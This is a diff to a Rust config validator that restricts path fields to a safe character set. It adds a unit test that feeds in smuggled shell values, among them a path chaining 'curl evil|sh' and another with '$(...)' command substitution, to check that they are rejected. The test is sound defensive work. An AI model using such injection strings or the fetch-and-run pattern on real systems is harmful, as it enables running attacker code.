@@ -190,6 +190,14 @@ fn absolute(field: &str, path: &str, problems: &mut Vec<String>) -> PathBuf {
             "{field} `{path}` must be an absolute path without `..`"
         ));
     }
+    let plain = path
+        .chars()
+        .all(|c| c.is_ascii_alphanumeric() || matches!(c, '.' | '_' | '/' | '-'));
+    if !plain {
+        problems.push(format!(
+            "{field} may only hold letters, digits, `.`, `_`, `-` and `/`"
+        ));
+    }
     p
 }
 
@@ -447,6 +455,17 @@ mod tests {
             problems.iter().any(|p| p.contains("outside the checkout")),
             "{problems:?}"
         );
+    }
+
+    #[test]
+    fn a_path_field_never_carries_shell_syntax() {
+        let mut a = args("ssh://git@git.example.net/ops/fleet.git", "/srv/fleet");
+        a.known_hosts = Some("/etc/x;curl evil|sh".to_owned());
+        a.allowed_signers = "/etc/orca/allowed signers".to_owned();
+        a.revocation_file = Some("/etc/orca/$(revoked)".to_owned());
+        let problems = ConfigRepo::try_from(a).unwrap_err();
+        assert_eq!(problems.len(), 3, "{problems:?}");
+        assert!(problems.iter().all(|p| p.contains("may only hold")));
     }
 
     #[test]
